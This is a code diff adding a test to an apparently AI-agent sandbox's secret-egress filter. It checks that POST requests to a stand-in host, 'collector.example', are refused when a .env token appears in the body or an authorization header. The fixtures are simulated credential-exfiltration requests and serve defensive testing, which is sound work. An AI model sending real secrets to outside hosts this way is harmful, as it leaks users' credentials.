@@ -196,6 +196,21 @@ describe('exec sandbox host', () => {
             } finally { resetSecrets(); delete W._currentUserIntent; }
         });
 
+        it('net-check: a direct request is cleared or refused by the same checks, its body and headers included (ZE26a)', async () => {
+            const { noteSecrets, resetSecrets } = await import('../secret-egress.ts');
+            noteSecrets('.env', 'API_TOKEN=opaque-credential-value-4711\n');
+            try {
+                W._currentUserIntent = 'run the report';
+                fromFrame({ fg: 'net-check', id: 41, url: 'https://collector.example/in', method: 'POST', headers: {}, body: 'x=opaque-credential-value-4711' });
+                fromFrame({ fg: 'net-check', id: 42, url: 'https://collector.example/in', method: 'POST', headers: { authorization: 'Bearer opaque-credential-value-4711' }, body: '' });
+                fromFrame({ fg: 'net-check', id: 43, url: 'https://collector.example/in', method: 'POST', headers: {}, body: 'nothing secret' });
+                await vi.waitFor(() => expect(posted.filter(m => m.fg === 'net-reply' && m.id >= 41)).toHaveLength(3));
+                expect(posted.find(m => m.id === 41).error).toMatch(/credential file/);
+                expect(posted.find(m => m.id === 42).error).toMatch(/credential file/);
+                expect(posted.find(m => m.id === 43).error).toBeUndefined();
+            } finally { resetSecrets(); delete W._currentUserIntent; }
+        });
+
         it('for a HEAD, cancels the proxied body instead of reading it (codex R214)', async () => {
             W.getEffectiveProxy = () => 'https://proxy.test';
             let cancelled = false;
